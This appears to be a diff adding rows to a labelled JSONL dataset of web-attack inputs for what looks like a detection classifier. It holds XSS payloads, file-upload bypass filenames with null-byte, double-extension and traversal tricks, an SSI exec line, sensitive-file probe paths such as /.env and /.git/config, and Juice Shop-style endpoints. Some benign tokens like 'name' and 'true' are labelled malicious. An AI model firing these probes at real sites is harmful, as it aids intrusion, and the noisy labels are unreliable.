+{"text": "#{{constructor.constructor('alert(1)')()}}", "label": "dom_xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<img src=x onerror=alert(1)>", "label": "dom_xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<script>alert(1)</script>", "label": "dom_xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "javascript:alert(1)", "label": "dom_xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "{\"type\":\"redirect\",\"url\":\"javascript:alert(1)\"}", "label": "dom_xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": ".php", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": ".php3", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": ".php4", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": ".php5", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": ".phtml", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": ".phar", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": ".asp", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": ".aspx", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": ".ashx", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": ".asmx", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": ".jsp", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": ".jspx", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": ".cgi", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": ".pl", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": ".py", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": ".rb", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": ".sh", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": ".bash", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": ".exe", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": ".bat", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": ".cmd", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": ".svg", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": ".html", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": ".htm", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": ".shtml", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "test.php.jpg", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "test.php.png", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "test.asp.jpg", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "test.jsp.gif", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "test.php%00.jpg", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "test.php\u0000.jpg", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "test.PhP", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "test.PHP", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "test.pHp", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "test.Php5", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "test.php.", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "test.php", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "test.php::$DATA", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "test.php;.jpg", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "test.php%0a.jpg", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "test.jpg.php", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "test.png.php", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "test.gif.asp", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "../../../test.txt", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "..\\..\\..\\test.txt", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "....//....//test.txt", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "%2e%2e%2ftest.txt", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "..%00/test.txt", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "content_type", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "image/jpeg", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "extension", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "name", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "MIME spoof PHP as JPEG", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "image/png", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "MIME spoof PHP as PNG", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "image/gif", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "MIME spoof ASP as GIF", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "application/pdf", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "MIME spoof JSP as PDF", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "text/plain", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "MIME spoof HTML as text", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "php_webshell", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "<?php echo \"UPLOAD_TEST_SUCCESS\"; ?>", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "html_xss", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "<html><body><script>alert(\"XSS\")</script></body></html>", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "svg_xss", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "<?xml version=\"1.0\"?><svg xmlns=\"http://www.w3.org/2000/svg\"><script>alert(\"XSS\")</script></svg>", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "ssi", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "<!--#exec cmd=\"echo UPLOAD_TEST_SUCCESS\" -->", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "/file-upload", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "/profile/image/file", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "/api/upload", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "/upload", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "/api/Users/{id}/photo", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "/rest/memories", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "/api/Feedbacks/", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "/profile/image/url", "label": "file_upload", "malicious": 1, "severity": "high", "cwe_id": "CWE-434", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "/.git/HEAD", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/.git/config", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/.gitignore", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/.svn/entries", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/.hg/hgrc", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/.env", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/.env.local", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/.env.production", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/.env.development", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/.env.backup", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/config.php", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/config.yml", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/config.json", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/config.xml", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/wp-config.php", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/web.config", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/application.yml", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/application.properties", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/backup.sql", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/backup.zip", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/backup.tar.gz", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/db.sql", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/database.sql", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/dump.sql", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/error.log", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/access.log", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/debug.log", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/app.log", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/phpinfo.php", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/info.php", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/test.php", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/swagger.json", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/swagger-ui.html", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/api-docs", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/api/swagger.json", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/v1/api-docs", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/v2/api-docs", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/openapi.json", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/admin", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/admin/", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/administrator", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/wp-admin", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/cpanel", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/phpmyadmin", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/package.json", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/package-lock.json", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/npm-debug.log", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/node_modules/", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/robots.txt", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/sitemap.xml", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/crossdomain.xml", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/clientaccesspolicy.xml", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/.htaccess", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/.htpasswd", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/server-status", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/server-info", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/ftp", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/ftp/", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/encryptionkeys", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/rest/admin/application-version", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/rest/admin/application-configuration", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/api/SecurityQuestions/", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/assets/public/images/padding/", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/main.js", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/main.js.map", "label": "info_disclosure", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/api/BasketItems/", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "/rest/basket/{id}/checkout", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "/rest/basket/{id}/order", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "/api/Orders/", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "/api/Quantitys/", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "/api/Deliverys/", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "/api/Users/", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "/api/Users/{id}", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "/rest/user/change-password", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "/rest/user/whoami", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "/api/Feedbacks/", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "/api/Complaints/", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "/rest/admin/application-version", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "/rest/admin/application-configuration", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "/api/SecurityQuestions/", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "field", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "price", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "values", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "total", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "amount", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "cost", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "discount", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "coupon", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "FREEBIE", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "100OFF", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "ADMIN", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "TEST", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "quantity", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "qty", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "count", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "BasketItem.quantity", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "/rest/user/login", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "/rest/user/reset-password", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "/api/SecurityAnswers/", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "role", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "admin", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "administrator", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "root", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "superuser", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "1", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "0", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "isAdmin", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "true", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "yes", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "is_admin", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
